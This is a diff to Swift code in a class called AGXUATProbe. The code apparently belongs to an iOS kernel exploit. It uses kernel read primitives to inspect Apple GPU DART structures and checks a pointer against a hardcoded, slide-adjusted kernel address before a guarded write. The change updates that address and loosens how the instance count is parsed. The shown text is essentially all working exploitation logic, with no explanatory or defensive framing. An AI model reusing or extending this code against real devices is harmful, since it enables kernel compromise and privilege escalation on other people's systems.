@@ -2337,7 +2337,7 @@ final class AGXUATProbe {
             return
         }
         let vp = ds_kreadptr(obj)
-        let expected = 0xffff_fff0_07d6_32d8 &+ slide
+        let expected = 0xffff_fff0_07d6_2c18 &+ slide
         emit(String(format: "DARTF: obj=0x%llx vp=0x%llx expected=0x%llx %@",
                     obj, vp, expected, vp == expected ? "MATCH" : "no-match"))
         let n9b0 = safeKread32(obj &+ 0x9b0) ?? 0
@@ -2351,17 +2351,23 @@ final class AGXUATProbe {
         emit(String(format: "DARTF: 9b0=0x%x 9b4=0x%x 9b8=0x%x 9bc=0x%x 9c0=0x%x 9c4=0x%x",
                     n9b0, ninst, npages, n9bc, n9c0, n9c4))
         emit(String(format: "DARTF: arr_raw=0x%llx arr=0x%llx", arrRaw, arr))
+        let nLow = ninst & 0xffff
+        let nHigh = ninst >> 16
+        emit(String(format: "DARTF: ninst32=0x%x low16=%u high16=0x%x",
+                    ninst, nLow, nHigh))
         guard vp == expected else {
             emit("DARTF: identity mismatch -> no write")
             return
         }
-        guard ninst > 0, ninst <= 64, arr != 0, ds_isvalid(arr),
+        var n = ninst
+        if n == 0 || n > 64 { n = nLow }
+        guard n > 0, n <= 64, arr != 0, ds_isvalid(arr),
               zoneVA(arr) || kernelStatic(arr) else {
             emit("DARTF: implausible count/array -> no write")
             return
         }
         var i = 0
-        while i < Int(min(ninst, 4)) {
+        while i < Int(min(n, 4)) {
             let base = arr &+ UInt64(i) &* 0x20
             let ptRaw = ds_kread64(base &+ 0x10)
             let pt = ds_kreadptr(base &+ 0x10)
